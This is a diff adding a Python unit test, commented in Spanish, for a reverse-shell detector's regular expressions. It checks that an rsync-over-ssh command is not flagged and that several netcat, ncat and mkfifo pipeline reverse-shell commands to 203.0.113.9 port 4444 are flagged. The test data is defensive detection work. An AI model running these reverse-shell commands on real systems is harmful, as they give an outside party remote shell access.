@@ -222,6 +222,15 @@ if __name__ == "__main__":
 
 
 class ShellReversaLocalTests(unittest.TestCase):
+    def test_rsync_con_ssh_no_es_netcat(self):
+        # «rsync … -e ssh» termina en «nc»: la regla de netcat exige la palabra completa
+        inocente = "rsync -avz -e ssh -i /home/u/.ssh/llave -p 65002 origen/ u@host:destino/"
+        for regla in (equipo.RSH_RE, equipo._RSH_OTROS):
+            self.assertIsNone(regla.search(inocente))
+            self.assertIsNone(regla.search("mkfifo /tmp/f && rsync origen/ destino/"))
+            for c in ("nc 203.0.113.9 4444 -e /bin/sh", "/usr/bin/ncat 203.0.113.9 4444 -e /bin/sh", "mkfifo /tmp/f; cat /tmp/f | sh | nc 203.0.113.9 4444 >/tmp/f"):
+                self.assertTrue(regla.search(c), c)
+
     def test_espera_local_no_es_shell_reversa(self):
         from sentinel.equipo import solo_destinos_locales as f
         self.assertTrue(f("bash -c until (echo > /dev/tcp/127.0.0.1/8080) 2>/dev/null; do sleep 1; done"))
